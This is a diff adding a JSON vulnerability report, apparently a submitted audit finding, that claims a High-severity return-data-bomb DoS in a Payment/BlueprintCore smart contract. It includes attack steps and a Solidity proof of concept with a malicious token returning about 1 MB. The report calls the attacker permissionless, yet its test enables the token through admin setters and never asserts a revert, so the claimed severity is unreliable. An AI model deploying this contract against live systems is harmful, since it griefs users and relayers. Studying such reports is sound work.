@@ -1,0 +1,55 @@
+{
+ "report_id": "9110",
+ "claimed_severity": "High",
+ "title": "Return-data bomb in `Payment.payWithERC20` lets a malicious ERC20 grief `createAgentWithToken` and DoS the paid agent-creation flow",
+ "target_contracts": [
+  "Payment",
+  "BlueprintCore"
+ ],
+ "target_functions": [
+  "payWithERC20",
+  "createAgent",
+  "createAgentWithToken",
+  "createAgentWithTokenWithSig",
+  "createAgentWithWhitelistUsers",
+  "updateWorkerDeploymentConfig",
+  "userTopUp"
+ ],
+ "preconditions": [
+  "feeCollectionWalletAddress is set",
+  "a payment address is enabled in paymentAddressEnableMp with a non-zero CREATE_AGENT_OP cost so the cost > 0 branch is taken",
+  "attacker has a projectId that does not yet exist (obtainable via createProjectID or a fresh bytes32)",
+  "attacker deploys a contract implementing the ERC20 selector surface whose transferFrom returns an unbounded returndata blob (e.g. fallback with assembly return(0, 1_000_000))"
+ ],
+ "attacker_capabilities": [
+  "any EOA / permissionless attacker",
+  "can deploy an arbitrary malicious ERC20 contract",
+  "can supply an arbitrary tokenAddress in calldata to createAgentWithToken",
+  "can submit transactions with a normal gas limit"
+ ],
+ "attack_steps": [
+  "Attacker deploys ReturnBombToken whose fallback returns ~1 MB of zeroed returndata for any selector, including transferFrom(address,address,uint256).",
+  "Attacker calls BlueprintCore.createAgentWithToken(projectId, base64Proposal, privateWorkerAddress, serverURL, address(ReturnBombToken)).",
+  "createAgent reads paymentOpCostMp[tokenAddress][CREATE_AGENT_OP], sees a non-zero cost, and calls payWithERC20(tokenAddress, cost, msg.sender, feeCollectionWalletAddress).",
+  "payWithERC20 executes the external call against ReturnBombToken; the callee returns 1 MB of data, the EVM copies it into memory, and memory-expansion plus returndata copy cost exhausts the gas stipend.",
+  "The transaction reverts out-of-gas; attacker repeats against any flow routing through payWithERC20 (including updateWorkerDeploymentConfig and userTopUp) to grief users and relayers."
+ ],
+ "claimed_impact": "A malicious ERC20 returning an unbounded returndata blob from transferFrom causes payWithERC20 to exhaust the transaction gas stipend, making paid agent-creation flows (createAgentWithToken, createAgentWithTokenWithSig, createAgentWithWhitelistUsers) revert out-of-gas and burning the gas of any user or relayer that touches the token, with no state change or CreateAgent event.",
+ "impact_type": "dos",
+ "has_coded_poc": true,
+ "coded_poc": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.26;\n\nimport {BlueprintTest} from \"./BlueprintV5.t.sol\";\n\ncontract ReturnBombToken {\n    fallback() external {\n        assembly {\n            // Return ~1 MB of zeroed returndata for any selector, including transferFrom.\n            return(0, 1_000_000)\n        }\n    }\n}\n\ncontract ReturnBombPoC is BlueprintTest {\n    function testReturnBombGriefsCreateAgent() public {\n        ReturnBombToken bomb = new ReturnBombToken();\n\n        // Enable the token as a payment address with a non-zero create-agent cost.\n        blueprint.addPaymentAddress(address(bomb));\n        blueprint.setCreateAgentTokenCost(address(bomb), 1e18);\n\n        address attacker = address(0xBEEF);\n        vm.deal(attacker, 100 ether);\n\n        // The external call to transferFrom returns 1 MB of data; the returndata copy\n        // exhausts the gas stipend and the whole transaction reverts OOG.\n        vm.prank(attacker);\n        blueprint.createAgentWithToken{gas: 500_000}(\n            projectId,\n            \"base64Proposal\",\n            address(0),\n            \"https://server\",\n            address(bomb)\n        );\n    }\n}",
+ "report_functions": [
+  "addPaymentAddress",
+  "createAgent",
+  "createAgentWithToken",
+  "createAgentWithTokenWithSig",
+  "createAgentWithWhitelistUsers",
+  "createProjectID",
+  "initialize",
+  "payWithERC20",
+  "setCreateAgentTokenCost",
+  "setFeeCollectionWalletAddress",
+  "updateWorkerDeploymentConfig",
+  "userTopUp"
+ ]
+}
